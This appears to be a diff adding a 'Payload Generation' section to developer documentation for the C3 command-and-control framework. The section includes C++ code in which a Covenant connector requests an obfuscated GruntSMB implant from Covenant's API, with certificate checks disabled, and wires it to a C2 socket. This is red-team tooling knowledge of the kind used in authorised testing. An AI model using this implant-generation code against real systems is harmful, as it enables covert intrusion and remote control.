@@ -282,4 +282,103 @@ The final 2 lines of the Covenant connector's constructor may cause confusion. T
 
 ## Payload Generation
 
+Payload generation is implemented in the `GeneratePayload` method, which in-turn is called from the `PeripheralCreationCommand` method as shown below.
 
+```c++
+MWR::ByteVector MWR::C3::Interfaces::Connectors::Covenant::PeripheralCreationCommand(ByteView connectionId, ByteView data, bool isX64)
+{
+	auto [pipeName, delay, jitter, connectAttempts] = data.Read<std::string, uint32_t, uint32_t, uint32_t>();
+
+	return ByteVector{}.Write(pipeName, GeneratePayload(connectionId, pipeName, delay, jitter, connectAttempts), connectAttempts);
+}
+```
+The arguments (eg. `pipeame`, `delay`, `jitter`) are provided by the user from the `AddPeripheralX` command, where X could be `Beacon` or `Grunt`. As we have yet to add a Grunt Peripheral to C3 at this stage, it is simpler to add a call to `GeneratePayload` at the end of the constructor. Once the Grunt Peripheral code is added we can remove this call and simply use the Web form.
+
+For payload generation we again turn to Covenant's API. The logic is simple: 
+
+1. Take user supplied arguments, such as the name of the SMB pipe to create.
+
+2. Make a PUT request to generate a GruntSMB template.
+
+3. Make a POST request to get the Base64 encoded .NET assembly in binary format.
+
+4. Create a socket connection to the C2Bridge port.
+
+5. Return the payload.
+
+It is worth noting that we do not need to know where the payload is being returned to, such information is part of C3's core code, and we wanted to make extensions to C3 as easy as possible. All the developer needs to do is make sure the payload is correct, and it will make it's way to the correct Relay.
+
+The logic for the above actions is as such:
+
+```c++
+MWR::ByteVector MWR::C3::Interfaces::Connectors::Covenant::GeneratePayload(ByteView binderId, std::string pipename, uint32_t delay, uint32_t jitter, uint32_t connectAttempts)
+{
+if (binderId.empty() || pipename.empty())
+		throw std::runtime_error{ OBF("Wrong parameters, cannot create payload") };
+
+	std::string authHeader = OBF("Bearer ") + this->m_token;
+	std::string contentHeader = OBF("Content-Type: application/json");
+	std::string binary;
+
+	web::http::client::http_client_config config;
+	config.set_validate_certificates(false);
+	web::http::client::http_client webClient(utility::conversions::to_string_t(this->m_webHost + OBF("/api/launchers/binary")), config);
+	web::http::http_request request;
+
+	//The data to create an SMB Grunt
+	json postData;
+	postData[OBF("id")] = this->m_ListenerId;
+	postData[OBF("smbPipeName")] = pipename;
+	postData[OBF("listenerId")] = this->m_ListenerId;
+	postData[OBF("outputKind")] = OBF("ConsoleApplication");
+	postData[OBF("implantTemplateId")] = 2; //for GruntSMB template
+	postData[OBF("dotNetFrameworkVersion")] = OBF("Net40");
+	postData[OBF("type")] = OBF("Wmic");
+	postData[OBF("delay")] = delay;
+	postData[OBF("jitterPercent")] = jitter;
+	postData[OBF("connectAttempts")] = connectAttempts;
+
+	//First we use a PUT to add our data as the template.
+	request = web::http::http_request(web::http::methods::PUT);
+	try
+	{
+		request.headers().set_content_type(utility::conversions::to_string_t("application/json"));
+		request.set_body(utility::conversions::to_string_t(postData.dump()));
+
+		request.headers().add(OBF_W(L"Authorization"), utility::conversions::to_string_t(authHeader));
+		pplx::task<web::http::http_response> task = webClient.request(request);
+		web::http::http_response resp = task.get();
+
+		//If we get 200 OK, then we use a POST to request the generation of the payload. We can reuse the previous data here.
+		if (resp.status_code() == web::http::status_codes::OK)
+		{
+			request.set_method(web::http::methods::POST);
+			task = webClient.request(request);
+			resp = task.get();
+
+			if (resp.status_code() == web::http::status_codes::OK)
+			{
+				auto respData = resp.extract_string();
+				json resp = json::parse(respData.get());
+				binary = resp[OBF("base64ILByteString")].get<std::string>(); //Contains the base64 encoded .NET assembly.
+			}
+			else
+				throw std::runtime_error(OBF("[Covenant] Non-200 HTTP code returned: ") + std::to_string(resp.status_code()));
+		}
+		else
+			throw std::runtime_error(OBF("[Covenant] Non-200 HTTP code returned: ") + std::to_string(resp.status_code()));
+
+		auto payload = cppcodec::base64_rfc4648::decode(binary);
+
+		//Finally connect to the socket.
+		auto connection = std::make_shared<Connection>(m_ListeningPostAddress, m_ListeningPostPort, std::static_pointer_cast<Covenant>(shared_from_this()), binderId);
+		m_ConnectionMap.emplace(std::string{ binderId }, std::move(connection));
+		return payload;
+	}
+	catch(std::exception&)
+	{
+		throw std::exception(OBF("Error generating payload"));
+	}
+}
+
+```
